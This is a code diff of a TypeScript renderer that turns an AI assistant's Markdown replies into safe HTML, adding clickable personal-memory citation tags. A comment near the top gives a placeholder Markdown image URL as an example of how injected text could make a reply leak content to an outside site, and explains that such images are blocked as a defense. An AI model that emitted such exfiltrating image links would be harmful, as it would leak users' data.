@@ -1,5 +1,5 @@
 // 把模型的 Markdown 答复转成安全的 HTML：
-//   - [E1] 这样的引用变成可点击的小标签，点击跳到下方对应的来源；
+//   - [E1] 这样的引用变成可点击的小标签，点击跳到下方对应的来源；[M12]（个人记忆）点开在右侧“记忆”页签；
 //   - 代码块（命令）顶部加一条，显示语言和“复制”按钮（点击由 MessageItem.vue 统一处理）；
 //   - 图片不显示，换成一个链接：![](https://别的网站/?q=…) 一显示就会把内容带出去，
 //     模型的答复、文档里的文字都可能被日志里的恶意文本带偏，所以一律不自动加载外站图片（主页面的 CSP 也不允许）。
@@ -46,10 +46,10 @@ marked.use({
  */
 export function renderMarkdown(text: string, messageId: number | string): string {
   const html = marked.parse(text, { async: false }) as string
-  const withCitations = html.replace(
-    /\[(E\d+)\]/g,
-    (_match, id: string) => `<a class="cite" href="#src-${messageId}-${id}">${id}</a>`,
-  )
+  const withCitations = html
+    .replace(/\[(E\d+)\]/g, (_match, id: string) => `<a class="cite" href="#src-${messageId}-${id}">${id}</a>`)
+    // 个人记忆 [M12]：另一种样子的小标签，点开在右侧“记忆”页签看这条记忆（后端只留提问人自己现在还算数的）
+    .replace(/\[M(\d+)\]/g, (_match, id: string) => `<a class="cite mem-cite" href="#mem-${id}" title="${escapeHTML(t('个人记忆（只是你说过的线索，不是证据）'))}">M${id}</a>`)
   return sanitize(withCitations)
 }
 
